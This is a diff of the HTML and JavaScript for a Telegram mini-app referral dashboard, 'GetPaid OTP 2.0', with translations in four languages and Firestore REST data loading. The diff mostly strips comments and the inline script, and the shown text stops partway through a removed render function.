@@ -8,7 +8,6 @@
 <script src="https://telegram.org/js/telegram-web-app.js"></script>
 <link rel="preconnect" href="https://fonts.googleapis.com"><link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
 <link href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@500;600;700;800&family=Hind+Siliguri:wght@500;600;700&display=swap" rel="stylesheet">
-<!-- কোনো সেটিং লাগে না — বট নিজেই লিংকে Firebase প্রজেক্টের নাম দিয়ে দেয় -->
 <style>
 :root{--bg:#0b0d18;--bg2:#10132250;--panel:#141830;--panel2:#1a1f3b;--line:rgba(255,255,255,.07);--line2:rgba(255,255,255,.12);
 --text:#eef0f7;--muted:#9097b0;--dim:#636b88;--gold:#f5c451;--gold2:#ffe08a;--green:#34d399;--green2:#86efac;--blue:#60a5fa;--violet:#8b7bff;--red:#fb7185;
@@ -23,7 +22,6 @@ body::before{content:'';position:fixed;inset:0;z-index:-1;pointer-events:none;ba
  radial-gradient(600px 420px at 30% 110%,rgba(139,123,255,.14),transparent 70%),var(--bg)}
 .num{font-variant-numeric:tabular-nums}
 .wrap{max-width:640px;margin:0 auto;padding:14px 14px calc(30px + var(--safe))}
-/* hero */
 .hero{position:relative;border-radius:26px;padding:18px;background:linear-gradient(135deg,rgba(139,123,255,.20),rgba(20,24,48,.9) 55%,rgba(52,211,153,.10));border:1px solid var(--line2);overflow:hidden}
 .hero::after{content:'';position:absolute;right:-60px;top:-60px;width:200px;height:200px;border-radius:50%;background:radial-gradient(circle,rgba(245,196,81,.22),transparent 70%)}
 .brand{display:flex;align-items:center;gap:8px;font-size:12px;font-weight:800;letter-spacing:.14em;color:var(--muted);text-transform:uppercase}
@@ -49,7 +47,6 @@ body::before{content:'';position:fixed;inset:0;z-index:-1;pointer-events:none;ba
 .big b{display:block;font-size:34px;font-weight:800;letter-spacing:-.02em;margin-top:2px;background:linear-gradient(90deg,#86efac,#34d399);-webkit-background-clip:text;color:transparent}
 .big .today{text-align:end}
 .big .today b{font-size:20px;background:none;color:var(--gold2)}
-/* link */
 .link{margin-top:12px;border-radius:var(--r);padding:12px;background:var(--panel);border:1px solid var(--line)}
 .link .t{display:flex;align-items:center;gap:8px;font-size:12px;font-weight:800;color:var(--muted);letter-spacing:.06em}
 .link code{display:block;margin-top:8px;padding:10px 12px;border-radius:12px;background:#0d1024;border:1px dashed rgba(245,196,81,.35);font:600 12.5px ui-monospace,Menlo,monospace;color:#ffe9b0;word-break:break-all}
@@ -58,7 +55,6 @@ body::before{content:'';position:fixed;inset:0;z-index:-1;pointer-events:none;ba
 .btn:active{transform:scale(.97)}
 .btn.gold{background:linear-gradient(135deg,#ffe08a,#f5c451 50%,#e3a52f);color:#2a1a00}
 .btn.ghost{background:var(--panel2);border:1px solid var(--line2)}
-/* tabs */
 .tabs{position:sticky;top:0;z-index:20;display:flex;gap:4px;margin:14px -14px 0;padding:8px 14px;background:rgba(11,13,24,.92);backdrop-filter:blur(10px);-webkit-backdrop-filter:blur(10px)}
 .tab{flex:1;padding:10px 4px;border-radius:12px;border:0;background:none;color:var(--muted);font:800 12.5px inherit;font-family:inherit;cursor:pointer;display:flex;align-items:center;justify-content:center;gap:5px;white-space:nowrap}
 .tab.on{background:var(--panel2);color:var(--text);box-shadow:inset 0 0 0 1px var(--line2)}
@@ -90,7 +86,6 @@ body::before{content:'';position:fixed;inset:0;z-index:-1;pointer-events:none;ba
 .lvi .ck{width:22px;height:22px;border-radius:50%;display:grid;place-items:center;font-size:11px;background:rgba(255,255,255,.07);color:var(--dim)}
 .lvi.ok .ck{background:#10b981;color:#fff}
 .lvi b{flex:1;font-weight:800}.lvi span{color:var(--muted)}.lvi em{font-style:normal;color:var(--green2);font-weight:800}
-/* chart */
 .seg{display:flex;gap:4px;background:#0f1227;border-radius:10px;padding:3px}
 .seg button{border:0;background:none;color:var(--muted);font:800 11px inherit;font-family:inherit;padding:5px 9px;border-radius:8px;cursor:pointer}
 .seg button.on{background:var(--panel2);color:var(--text)}
@@ -101,7 +96,6 @@ body::before{content:'';position:fixed;inset:0;z-index:-1;pointer-events:none;ba
 .chart .c em{position:absolute;bottom:calc(100% + 2px);left:50%;transform:translateX(-50%);font-style:normal;font-size:9.5px;color:var(--muted);white-space:nowrap;display:none}
 .chart .c:hover em,.chart .c.t em{display:block}
 .axis{display:flex;justify-content:space-between;margin-top:6px;color:var(--dim);font-size:10px}
-/* referrals */
 .tools{display:flex;gap:8px;align-items:center}
 .search{flex:1;position:relative}
 .search input{width:100%;padding:11px 12px 11px 36px;border-radius:14px;border:1px solid var(--line2);background:var(--panel);color:var(--text);font:600 13.5px inherit;font-family:inherit;outline:none}
@@ -127,7 +121,6 @@ body::before{content:'';position:fixed;inset:0;z-index:-1;pointer-events:none;ba
 .avw{position:relative;flex-shrink:0}
 .avw .st{position:absolute;right:0;bottom:0;width:12px;height:12px;border:2px solid var(--panel)}
 .more{display:block;width:100%;margin-top:10px}
-/* live */
 .lhead{display:grid;grid-template-columns:repeat(3,1fr);gap:8px}
 .feed{display:grid;gap:8px;margin-top:12px}
 .ev{display:flex;align-items:center;gap:12px;padding:11px;border-radius:16px;background:var(--panel);border:1px solid var(--line)}
@@ -142,7 +135,6 @@ body::before{content:'';position:fixed;inset:0;z-index:-1;pointer-events:none;ba
 .empty{text-align:center;padding:34px 16px;color:var(--muted);border-radius:var(--r);background:var(--panel);border:1px dashed var(--line2);line-height:1.6}
 .empty i{display:block;font-style:normal;font-size:34px;margin-bottom:8px}
 .empty b{display:block;color:var(--text);font-size:15px;margin-bottom:2px}
-/* top */
 .podium{display:grid;grid-template-columns:1fr 1.15fr 1fr;gap:8px;align-items:end}
 .pd{border-radius:18px;padding:14px 8px 12px;text-align:center;background:var(--panel);border:1px solid var(--line);min-width:0}
 .pd.p1{padding-top:18px;background:linear-gradient(180deg,rgba(245,196,81,.20),var(--panel));border-color:rgba(245,196,81,.4)}
@@ -159,7 +151,6 @@ body::before{content:'';position:fixed;inset:0;z-index:-1;pointer-events:none;ba
 .myrank{display:flex;align-items:center;gap:12px;padding:14px;border-radius:18px;background:linear-gradient(135deg,rgba(139,123,255,.2),rgba(20,24,48,.95));border:1px solid rgba(139,123,255,.4);margin-bottom:12px}
 .myrank b{font-size:26px;font-weight:800}
 .myrank span{color:var(--muted);font-size:12.5px}
-/* sheet */
 .mask{position:fixed;inset:0;z-index:50;background:rgba(3,5,12,.6);opacity:0;pointer-events:none;transition:opacity .2s}
 .mask.on{opacity:1;pointer-events:auto}
 .sheet{position:fixed;left:0;right:0;bottom:0;z-index:51;max-width:640px;margin:0 auto;max-height:86vh;overflow:auto;border-radius:26px 26px 0 0;background:#131731;border:1px solid var(--line2);border-bottom:0;padding:10px 16px calc(20px + var(--safe));transform:translateY(calc(100% + 40px));visibility:hidden;transition:transform .3s cubic-bezier(.2,.8,.2,1),visibility 0s .3s}
@@ -179,6 +170,7 @@ body::before{content:'';position:fixed;inset:0;z-index:-1;pointer-events:none;ba
 .err{padding:60px 20px;text-align:center;color:var(--muted);line-height:1.7}
 .err i{font-style:normal;font-size:44px;display:block;margin-bottom:10px}
 @media (max-width:360px){.grid{grid-template-columns:repeat(2,1fr)}.big b{font-size:28px}}
+body{-webkit-user-select:none;user-select:none;-webkit-touch-callout:none}input,textarea{-webkit-user-select:text;user-select:text}img{pointer-events:none;-webkit-user-drag:none}
 </style>
 </head>
 <body>
@@ -195,21 +187,17 @@ body::before{content:'';position:fixed;inset:0;z-index:-1;pointer-events:none;ba
       <div class="today"><span data-t="today"></span><b class="num" id="bigToday">0.00</b></div>
     </div>
   </div>
-
   <div class="link">
     <div class="t">🔗 <span data-t="yourLink"></span></div>
     <code id="link">…</code>
     <div class="btns"><button class="btn ghost" id="bCopy">📋 <span data-t="copy"></span></button><button class="btn gold" id="bShare">📤 <span data-t="share"></span></button></div>
   </div>
-
   <div class="tabs" id="tabs">
     <button class="tab on" data-p="ov">📊 <span data-t="tOverview"></span></button>
     <button class="tab" data-p="rf">👥 <span data-t="tRefs"></span></button>
     <button class="tab" data-p="lv"><i class="dot"></i> <span data-t="tLive"></span></button>
     <button class="tab" data-p="tp">🏆 <span data-t="tTop"></span></button>
   </div>
-
-  <!-- 📊 Overview -->
   <div class="page on" id="p-ov">
     <div class="sec"><div class="grid" id="tiles"></div></div>
     <div class="sec"><h3>💰 <span data-t="income"></span></h3><div class="inc3" id="inc3"></div></div>
@@ -218,8 +206,6 @@ body::before{content:'';position:fixed;inset:0;z-index:-1;pointer-events:none;ba
       <div class="seg" id="seg"><button class="on" data-m="a" data-t="mIncome"></button><button data-m="o">OTP</button><button data-m="j" data-t="mJoins"></button></div></h3>
       <div class="card"><div class="chart" id="chart"></div><div class="axis" id="axis"></div></div></div>
   </div>
-
-  <!-- 👥 Referrals -->
   <div class="page" id="p-rf">
     <div class="sec">
       <div class="tools"><div class="search"><input id="q" type="search" autocomplete="off"></div></div>
@@ -228,344 +214,18 @@ body::before{content:'';position:fixed;inset:0;z-index:-1;pointer-events:none;ba
       <button class="btn ghost more" id="more" style="display:none"></button>
     </div>
   </div>
-
-  <!-- ⚡ Live -->
   <div class="page" id="p-lv">
     <div class="sec"><div class="lhead" id="lhead"></div></div>
     <div class="sec"><h3><span class="live" style="margin:0">LIVE</span> <span data-t="liveFeed"></span></h3><div class="feed" id="feed"></div></div>
   </div>
-
-  <!-- 🏆 Top -->
   <div class="page" id="p-tp">
     <div class="sec" id="topBox"></div>
   </div>
-
   <div class="foot">GetPaid OTP 2.0 · <span data-t="footer"></span></div>
 </div>
-
 <div class="mask" id="mask"></div>
 <div class="sheet" id="sheet"><div class="grab"></div><div id="sheetIn"></div></div>
 <div class="toast" id="toast"></div>
-
-<script>
-'use strict';
-const tg = window.Telegram && Telegram.WebApp;
-try { tg.ready(); tg.expand(); tg.setHeaderColor && tg.setHeaderColor('#0b0d18'); tg.setBackgroundColor && tg.setBackgroundColor('#0b0d18'); } catch (e) {}
-const Q = new URLSearchParams(location.search);
-const KEY = (Q.get('k') || '').replace(/[^a-f0-9]/g, '');
-const LANG = ['bn', 'en', 'hi', 'ar'].includes(Q.get('l')) ? Q.get('l') : 'bn';
-const $ = id => document.getElementById(id);
-const esc = s => String(s ?? '').replace(/[&<>"']/g, m => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' }[m]));
-
-/* ───── 🌐 ৪ ভাষা ───── */
-const T = {
- bn: { totalEarned: 'মোট রেফারেল আয়', today: 'আজ', yourLink: 'আপনার রেফারেল লিংক', copy: 'কপি', share: 'শেয়ার করুন', tOverview: 'ওভারভিউ', tRefs: 'রেফারেল', tLive: 'লাইভ', tTop: 'টপ',
-   income: 'আয়ের হিসাব', level: 'লেভেল', last14: 'গত ১৪ দিন', mIncome: 'আয়', mJoins: 'জয়েন', joined: 'জয়েন করেছে', active: 'অ্যাক্টিভ', now: 'এখন কাজ করছে', otp: 'মোট OTP', rate: 'প্রতি OTP', bonus: 'লেভেল বোনাস',
-   d7: 'গত ৭ দিন', d30: 'গত ৩০ দিন', tk: 'টাকা', people: 'জন', search: 'নাম বা @username খুঁজুন', fAll: 'সবাই', fNow: '🟢 এখন কাজ করছে', fAct: 'অ্যাক্টিভ', fIdle: 'OTP দেয়নি', sTop: 'বেশি আয়', sNew: 'নতুন', sOtp: 'বেশি OTP',
-   noRefs: 'এখনো কেউ জয়েন করেনি', noRefsS: 'উপরের লিংক শেয়ার করে প্রথম রেফারেল আনুন!', noMatch: 'কাউকে পাওয়া যায়নি', showMore: 'আরো দেখুন', joinedOn: 'জয়েন', lastAct: 'শেষ কাজ', never: 'এখনো না', earnedForYou: 'আপনাকে দিয়েছে', share_: 'আপনার আয়ের অংশ',
-   status: 'অবস্থা', stNow: '🟢 এখন কাজ করছে', stAct: '🔵 অ্যাক্টিভ', stIdle: '⚪️ এখনো OTP দেয়নি', recent: 'সাম্প্রতিক কাজ', noRecent: 'সাম্প্রতিক কোনো কাজ নেই',
-   liveFeed: 'লাইভ অ্যাক্টিভিটি', lToday: 'আজকের OTP', lEarn: 'আজকের আয়', lNow: 'এখন কাজ করছে', noFeed: 'এখনো কোনো অ্যাক্টিভিটি নেই', noFeedS: 'আপনার রেফারেল জয়েন করলে বা OTP দিলে এখানে সাথে সাথে দেখাবে।',
-   evJoin: '<b>{n}</b> আপনার লিংক দিয়ে জয়েন করেছে 🎉', evOtp: '<b>{n}</b> {o}টি OTP দিয়েছে', evLevel: '🏅 লেভেল আপ! আপনি এখন <b>{n}</b>', evBonus: '+{b} টাকা বোনাস',
-   ago_s: '{n} সেকেন্ড আগে', ago_m: '{n} মিনিট আগে', ago_h: '{n} ঘণ্টা আগে', ago_d: '{n} দিন আগে', justNow: 'এইমাত্র',
-   yourRank: 'আপনার র‍্যাংক', of: '{n} জনের মধ্যে', notRanked: 'একজন রেফার করলেই লিস্টে চলে আসবেন!', refs: 'রেফারেল', topEmpty: 'এখনো কোনো টপ রেফারার নেই',
-   nextLv: 'পরের লেভেল', more: 'আরো {n} জন লাগবে', maxLv: '👑 আপনি সবচেয়ে উঁচু লেভেলে!', noLv: 'লেভেল এখনো নেই', starter: 'স্টার্টার', perOtp: 'প্রতি OTP', lvBy: { active: 'শুধু যারা OTP দিয়েছে তারা গণ্য', all: 'যত জন জয়েন করেছে সবাই গণ্য' },
-   copied: '✅ লিংক কপি হয়েছে', newEv: '⚡ নতুন অ্যাক্টিভিটি!', footer: 'রেফার করুন · আয় করুন · বড় হন', noKey: 'বট থেকে খুলুন', noKeyS: 'বটে 🎁 রেফার করে আয় → 📊 রেফার ড্যাশবোর্ড চাপুন।', syncing: 'ড্যাশবোর্ড তৈরি হচ্ছে…', syncingS: 'কয়েক সেকেন্ড অপেক্ষা করুন। না এলে বটে একবার 🎁 রেফার করে আয় খুলে আবার আসুন।', rank: 'র‍্যাংক' },
- en: { totalEarned: 'Total referral income', today: 'Today', yourLink: 'Your referral link', copy: 'Copy', share: 'Share', tOverview: 'Overview', tRefs: 'Referrals', tLive: 'Live', tTop: 'Top',
-   income: 'Income', level: 'Level', last14: 'Last 14 days', mIncome: 'Income', mJoins: 'Joins', joined: 'Joined', active: 'Active', now: 'Working now', otp: 'Total OTP', rate: 'Per OTP', bonus: 'Level bonus',
-   d7: 'Last 7 days', d30: 'Last 30 days', tk: 'Tk', people: '', search: 'Search name or @username', fAll: 'All', fNow: '🟢 Working now', fAct: 'Active', fIdle: 'No OTP yet', sTop: 'Top income', sNew: 'Newest', sOtp: 'Most OTP',
-   noRefs: 'Nobody has joined yet', noRefsS: 'Share your link above to get your first referral!', noMatch: 'No one found', showMore: 'Show more', joinedOn: 'Joined', lastAct: 'Last active', never: 'Not yet', earnedForYou: 'Earned for you', share_: 'Share of your income',
-   status: 'Status', stNow: '🟢 Working now', stAct: '🔵 Active', stIdle: '⚪️ No OTP yet', recent: 'Recent activity', noRecent: 'No recent activity',
-   liveFeed: 'Live activity', lToday: "Today's OTP", lEarn: "Today's income", lNow: 'Working now', noFeed: 'No activity yet', noFeedS: 'When your referrals join or send OTPs, it shows up here instantly.',
-   evJoin: '<b>{n}</b> joined with your link 🎉', evOtp: '<b>{n}</b> sent {o} OTP', evLevel: '🏅 Level up! You are now <b>{n}</b>', evBonus: '+{b} Tk bonus',
-   ago_s: '{n}s ago', ago_m: '{n}m ago', ago_h: '{n}h ago', ago_d: '{n}d ago', justNow: 'just now',
-   yourRank: 'Your rank', of: 'of {n}', notRanked: 'One referral gets you on the board!', refs: 'referrals', topEmpty: 'No top referrers yet',
-   nextLv: 'Next level', more: '{n} more needed', maxLv: '👑 You are at the highest level!', noLv: 'No levels yet', starter: 'Starter', perOtp: 'per OTP', lvBy: { active: 'Only referrals who sent OTP count', all: 'Everyone who joined counts' },
-   copied: '✅ Link copied', newEv: '⚡ New activity!', footer: 'Share · Earn · Grow', noKey: 'Open it from the bot', noKeyS: 'In the bot tap 🎁 Refer & Earn → 📊 Referral Dashboard.', syncing: 'Preparing your dashboard…', syncingS: 'Give it a few seconds. If nothing shows, open 🎁 Refer & Earn in the bot once and come back.', rank: 'Rank' },
- hi: { totalEarned: 'कुल रेफरल कमाई', today: 'आज', yourLink: 'आपका रेफरल लिंक', copy: 'कॉपी', share: 'शेयर करें', tOverview: 'ओवरव्यू', tRefs: 'रेफरल', tLive: 'लाइव', tTop: 'टॉप',
-   income: 'कमाई', level: 'लेवल', last14: 'पिछले 14 दिन', mIncome: 'कमाई', mJoins: 'जॉइन', joined: 'जॉइन किए', active: 'एक्टिव', now: 'अभी काम कर रहे', otp: 'कुल OTP', rate: 'हर OTP', bonus: 'लेवल बोनस',
-   d7: 'पिछले 7 दिन', d30: 'पिछले 30 दिन', tk: 'टका', people: '', search: 'नाम या @username खोजें', fAll: 'सभी', fNow: '🟢 अभी काम कर रहे', fAct: 'एक्टिव', fIdle: 'OTP नहीं दिया', sTop: 'ज़्यादा कमाई', sNew: 'नए', sOtp: 'ज़्यादा OTP',
-   noRefs: 'अभी तक कोई नहीं जुड़ा', noRefsS: 'ऊपर का लिंक शेयर करके पहला रेफरल लाएं!', noMatch: 'कोई नहीं मिला', showMore: 'और देखें', joinedOn: 'जॉइन', lastAct: 'आखिरी काम', never: 'अभी नहीं', earnedForYou: 'आपको दिया', share_: 'आपकी कमाई का हिस्सा',
-   status: 'स्थिति', stNow: '🟢 अभी काम कर रहे', stAct: '🔵 एक्टिव', stIdle: '⚪️ अभी OTP नहीं दिया', recent: 'हाल का काम', noRecent: 'हाल में कोई काम नहीं',
-   liveFeed: 'लाइव एक्टिविटी', lToday: 'आज के OTP', lEarn: 'आज की कमाई', lNow: 'अभी काम कर रहे', noFeed: 'अभी कोई एक्टिविटी नहीं', noFeedS: 'आपके रेफरल जॉइन करें या OTP दें तो यहां तुरंत दिखेगा।',
-   evJoin: '<b>{n}</b> ने आपके लिंक से जॉइन किया 🎉', evOtp: '<b>{n}</b> ने {o} OTP भेजे', evLevel: '🏅 लेवल अप! अब आप <b>{n}</b> हैं', evBonus: '+{b} टका बोनस',
-   ago_s: '{n} सेकंड पहले', ago_m: '{n} मिनट पहले', ago_h: '{n} घंटे पहले', ago_d: '{n} दिन पहले', justNow: 'अभी',
-   yourRank: 'आपकी रैंक', of: '{n} में से', notRanked: 'एक रेफरल से आप लिस्ट में आ जाएंगे!', refs: 'रेफरल', topEmpty: 'अभी कोई टॉप रेफरर नहीं',
-   nextLv: 'अगला लेवल', more: '{n} और चाहिए', maxLv: '👑 आप सबसे ऊंचे लेवल पर हैं!', noLv: 'अभी लेवल नहीं', starter: 'स्टार्टर', perOtp: 'हर OTP', lvBy: { active: 'सिर्फ OTP देने वाले गिने जाते हैं', all: 'सभी जुड़े लोग गिने जाते हैं' },
-   copied: '✅ लिंक कॉपी हुआ', newEv: '⚡ नई एक्टिविटी!', footer: 'शेयर करें · कमाएं · बढ़ें', noKey: 'बॉट से खोलें', noKeyS: 'बॉट में 🎁 रेफर करें → 📊 रेफरल डैशबोर्ड दबाएं।', syncing: 'डैशबोर्ड तैयार हो रहा है…', syncingS: 'कुछ सेकंड रुकें। न आए तो बॉट में एक बार 🎁 रेफर पेज खोलें।', rank: 'रैंक' },
- ar: { totalEarned: 'إجمالي دخل الإحالات', today: 'اليوم', yourLink: 'رابط الإحالة الخاص بك', copy: 'نسخ', share: 'مشاركة', tOverview: 'نظرة عامة', tRefs: 'الإحالات', tLive: 'مباشر', tTop: 'الأفضل',
-   income: 'الدخل', level: 'المستوى', last14: 'آخر 14 يومًا', mIncome: 'الدخل', mJoins: 'انضمام', joined: 'انضموا', active: 'نشطون', now: 'يعملون الآن', otp: 'إجمالي OTP', rate: 'لكل OTP', bonus: 'مكافأة المستوى',
-   d7: 'آخر 7 أيام', d30: 'آخر 30 يومًا', tk: 'تاكا', people: '', search: 'ابحث بالاسم أو @username', fAll: 'الكل', fNow: '🟢 يعملون الآن', fAct: 'نشطون', fIdle: 'بلا OTP', sTop: 'الأعلى دخلًا', sNew: 'الأحدث', sOtp: 'الأكثر OTP',
-   noRefs: 'لم ينضم أحد بعد', noRefsS: 'شارك رابطك أعلاه لتحصل على أول إحالة!', noMatch: 'لا يوجد أحد', showMore: 'عرض المزيد', joinedOn: 'انضم', lastAct: 'آخر نشاط', never: 'ليس بعد', earnedForYou: 'ربحك منه', share_: 'نسبته من دخلك',
-   status: 'الحالة', stNow: '🟢 يعمل الآن', stAct: '🔵 نشط', stIdle: '⚪️ لم يرسل OTP بعد', recent: 'النشاط الأخير', noRecent: 'لا يوجد نشاط حديث',
-   liveFeed: 'النشاط المباشر', lToday: 'OTP اليوم', lEarn: 'دخل اليوم', lNow: 'يعملون الآن', noFeed: 'لا يوجد نشاط بعد', noFeedS: 'عندما ينضم المُحالون أو يرسلون OTP يظهر هنا فورًا.',
-   evJoin: '<b>{n}</b> انضم عبر رابطك 🎉', evOtp: '<b>{n}</b> أرسل {o} OTP', evLevel: '🏅 ترقية! أنت الآن <b>{n}</b>', evBonus: '+{b} تاكا مكافأة',
-   ago_s: 'قبل {n} ث', ago_m: 'قبل {n} د', ago_h: 'قبل {n} س', ago_d: 'قبل {n} يوم', justNow: 'الآن',
-   yourRank: 'ترتيبك', of: 'من {n}', notRanked: 'إحالة واحدة تضعك في القائمة!', refs: 'إحالات', topEmpty: 'لا يوجد أفضل مُحيلين بعد',
-   nextLv: 'المستوى التالي', more: 'تحتاج {n} إضافية', maxLv: '👑 أنت في أعلى مستوى!', noLv: 'لا توجد مستويات بعد', starter: 'مبتدئ', perOtp: 'لكل OTP', lvBy: { active: 'تُحتسب فقط الإحالات التي أرسلت OTP', all: 'يُحتسب كل من انضم' },
-   copied: '✅ تم نسخ الرابط', newEv: '⚡ نشاط جديد!', footer: 'شارك · اربح · تقدّم', noKey: 'افتحها من البوت', noKeyS: 'في البوت اضغط 🎁 ادعُ واربح ← 📊 لوحة الإحالات.', syncing: 'جارٍ تجهيز لوحتك…', syncingS: 'انتظر بضع ثوانٍ. إن لم تظهر افتح 🎁 ادعُ واربح في البوت مرة ثم عد.', rank: 'الترتيب' },
-};
-const L = T[LANG];
-const t = (k, v = {}) => String(L[k] ?? T.en[k] ?? k).replace(/\{(\w+)\}/g, (_, x) => v[x] ?? '');
-document.documentElement.lang = LANG; document.body.lang = LANG;
-if (LANG === 'ar') document.documentElement.dir = 'rtl';
-document.querySelectorAll('[data-t]').forEach(el => el.textContent = t(el.dataset.t));
-$('q').placeholder = t('search');
-
-/* ───── 🔢 সংখ্যা ───── */
-function fmt(a) {
-  a = Math.round((+a || 0) * 1e6) / 1e6;
-  if (a === 0) return '0.00';
-  let s = a.toFixed(Math.abs(a) >= 1 ? 4 : 6).replace(/0+$/, '');
-  const dec = (s.split('.')[1] || '').length;
-  return dec < 2 ? a.toFixed(2) : s;
-}
-const int = n => Number(n || 0).toLocaleString('en-US');
-const tk = a => fmt(a) + ' ' + t('tk');
-function ago(ms) {
-  if (!ms) return t('never');
-  const s = Math.max(0, Math.floor((Date.now() - ms) / 1000));
-  if (s < 5) return t('justNow');
-  if (s < 60) return t('ago_s', { n: s });
-  if (s < 3600) return t('ago_m', { n: Math.floor(s / 60) });
-  if (s < 86400) return t('ago_h', { n: Math.floor(s / 3600) });
-  return t('ago_d', { n: Math.floor(s / 86400) });
-}
-const dateOf = sec => sec ? new Date(sec * 1000).toLocaleDateString(LANG === 'bn' ? 'bn-BD' : (LANG === 'hi' ? 'hi-IN' : (LANG === 'ar' ? 'ar' : 'en-GB')), { day: 'numeric', month: 'short', year: 'numeric' }) : '—';
-const haptic = (k = 'light') => { try { tg.HapticFeedback.impactOccurred(k); } catch (e) {} };
-let toastT; function toast(m) { const el = $('toast'); el.textContent = m; el.classList.add('on'); clearTimeout(toastT); toastT = setTimeout(() => el.classList.remove('on'), 2200); }
-
-/* ───── 👤 প্রোফাইল ছবি (Firebase av/<aid>) ───── */
-const AV = {}, AVQ = {};
-const COLORS = ['#7c6cff', '#16a34a', '#0284c7', '#d97706', '#db2777', '#0d9488', '#ea580c', '#7c3aed'];
-const colorFor = s => COLORS[[...String(s)].reduce((a, c) => (a * 31 + c.charCodeAt(0)) >>> 0, 7) % COLORS.length];
-function avHtml(aid, name, size = 44, seed = '') {
-  const ini = esc(([...String(name || '?').replace(/^@/, '').trim()][0] || '?').toUpperCase());
-  const src = aid && AV[aid];
-  if (aid && AV[aid] === undefined) loadAv(aid);
-  return `<div class="av" data-av="${esc(aid || '')}" style="width:${size}px;height:${size}px;font-size:${Math.round(size * .4)}px;background:${colorFor(seed || name)}">${src ? `<img src="${src}" alt="">` : ini}</div>`;
-}
-function loadAv(aid) {
-  if (AVQ[aid]) return; AVQ[aid] = 1;
-  try { const c = localStorage.getItem('av_' + aid); if (c) { AV[aid] = c; return paintAv(aid); } } catch (e) {}
-  FS.get('rd_av/' + aid).then(doc => {
-    const v = doc ? doc.d : '';
-    if (typeof v === 'string' && v.startsWith('data:image')) { AV[aid] = v; try { localStorage.setItem('av_' + aid, v); } catch (e) {} paintAv(aid); } else AV[aid] = '';
-  }).catch(() => { AV[aid] = ''; });
-}
-function paintAv(aid) { document.querySelectorAll(`[data-av="${aid}"]`).forEach(el => { if (!el.querySelector('img')) el.innerHTML = `<img src="${AV[aid]}" alt="">`; }); }
-
-/* ───── 🔥 Firestore (REST — কোনো SDK বা সার্ভার লাগে না, প্রজেক্টের নাম বট লিংকে দেয়) ───── */
-const PROJECT = (Q.get('p') || '').replace(/[^a-z0-9-]/gi, '');
-const BASE = `https://firestore.googleapis.com/v1/projects/${PROJECT}/databases/(default)/documents`;
-function dec(v) {
-  if (!v || typeof v !== 'object') return null;
-  if ('integerValue' in v) return Number(v.integerValue);
-  if ('doubleValue' in v) return Number(v.doubleValue);
-  if ('stringValue' in v) return v.stringValue;
-  if ('booleanValue' in v) return v.booleanValue;
-  if ('nullValue' in v) return null;
-  if ('timestampValue' in v) return v.timestampValue;
-  if ('mapValue' in v) return decFields((v.mapValue || {}).fields || {});
-  if ('arrayValue' in v) return ((v.arrayValue || {}).values || []).map(dec);
-  return null;
-}
-function decFields(f) { const o = {}; for (const k in f) o[k] = dec(f[k]); return o; }
-const FS = {
-  get: path => fetch(`${BASE}/${path}`).then(r => r.status === 404 ? null : (r.ok ? r.json() : Promise.reject(r.status))).then(d => d && d.fields ? decFields(d.fields) : null),
-  feed: (key, after) => fetch(`${BASE}/rd_feed/${key}:runQuery`, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ structuredQuery: Object.assign(
-      { from: [{ collectionId: 'ev' }], orderBy: [{ field: { fieldPath: 't' }, direction: 'DESCENDING' }], limit: 60 },
-      after ? { where: { fieldFilter: { field: { fieldPath: 't' }, op: 'GREATER_THAN', value: { integerValue: String(after) } } } } : {}) }) })
-    .then(r => r.ok ? r.json() : Promise.reject(r.status))
-    .then(rows => (rows || []).filter(x => x.document).map(x => ({ id: x.document.name.split('/').pop(), v: decFields(x.document.fields || {}) }))),
-};
-let liveOk = 0; function setLive(on) { liveOk = on ? Date.now() : 0; $('live').classList.toggle('off', !on); }
-
-/* ───── অবস্থা ───── */
-let D = null, FEED = {}, TOP = null, firstFeed = true;
-const UI = { chart: 'a', filter: 'all', sort: 'top', q: '', show: 40 };
-
-if (!KEY || !PROJECT) {
-  $('app').innerHTML = `<div class="err"><i>🔒</i><b>${esc(t('noKey'))}</b><br>${esc(t('noKeyS'))}</div>`;
-} else {
-  // ⚡ লাইভ: ড্যাশবোর্ড ২–৪ সেকেন্ড পর পর দেখে; কিছু বদলালেই শুধু নতুন অ্যাক্টিভিটিগুলো আনে (খরচ খুব কম)
-  let lastUpd = -1, lastT = 0, lastFeedAt = 0, busy = false;
-  const pullFeed = () => FS.feed(KEY, lastT).then(rows => {
-    const fresh = [];
-    rows.forEach(({ id, v }) => { if (!FEED[id]) { FEED[id] = v; if (!firstFeed) fresh.push(id); } lastT = Math.max(lastT, +v.t || 0); });
-    const ids = Object.keys(FEED).sort((a, b) => (FEED[b].t || 0) - (FEED[a].t || 0));
-    ids.slice(80).forEach(id => delete FEED[id]);
-    firstFeed = false; lastFeedAt = Date.now();
-    renderFeed(fresh);
-    if (fresh.length) { haptic('medium'); toast(t('newEv')); }
-  });
-  const tick = () => {
-    if (busy || document.hidden) return; busy = true;
-    FS.get('rd_dash/' + KEY).then(doc => {
-      setLive(true);
-      if (doc && doc.upd !== lastUpd) { lastUpd = doc.upd; D = doc; renderAll(); return pullFeed(); }
-      if (Date.now() - lastFeedAt > 20000) return pullFeed();
-    }).catch(() => setLive(false)).finally(() => { busy = false; });
-  };
-  tick();
-  (function loop() { setTimeout(() => { tick(); loop(); }, $('p-lv').classList.contains('on') ? 2000 : 4000); })();
-  document.addEventListener('visibilitychange', () => { if (!document.hidden) tick(); });
-  setTimeout(() => { if (!D) $('meName').innerHTML = `<span style="font-size:15px">⏳ ${esc(t('syncing'))}</span>`, $('meSub').textContent = t('syncingS'); }, 6000);
-}
-
-/* ───── 🖌 আঁকা ───── */
-function renderAll() {
-  if (!D) return;
-  const u = D.u || {}, s = D.s || {};
-  $('meAv').outerHTML = avHtml(u.av, u.n, 64, KEY).replace('class="av"', 'class="av" id="meAv"');
-  $('meName').textContent = u.n || 'GetPaid Member';
-  $('meSub').textContent = [u.un ? '@' + u.un : '', u.id ? 'ID ' + u.id : ''].filter(Boolean).join(' · ');
-  const lv = D.lv;
-  $('meChips').innerHTML = `<span class="chip g">🏅 ${esc(lv && lv.cur ? lv.cur : t('starter'))}</span>` + (D.rank ? `<span class="chip v">🏆 ${esc(t('rank'))} #${int(D.rank)}</span>` : '') + `<span class="chip">👥 ${int(s.j)}</span>`;
